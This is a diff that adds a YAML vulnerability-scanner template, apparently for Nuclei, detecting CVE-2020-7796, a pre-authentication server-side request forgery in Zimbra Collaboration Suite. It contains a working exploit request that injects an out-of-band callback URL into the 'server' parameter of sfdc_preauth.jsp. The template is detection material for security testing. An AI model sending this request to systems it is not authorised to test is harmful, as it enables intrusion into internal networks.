@@ -1,0 +1,29 @@
+id: zimbra-preauth-ssrf
+info:
+  name: Zimbra Collaboration Suite - Server-Side Request Forgery
+  severity: critical
+  tags:
+  - zimbra
+  - ssrf
+  - oast
+  - vuln
+  cve: CVE-2020-7796
+requests:
+- raw:
+  - 'GET /service/error/sfdc_preauth.jsp?session=s&userid=1&server=http://{{interactsh-url}}%23.salesforce.com/ HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Accept: */*
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - http
+fingerprint:
+  technologies:
+  - zimbra
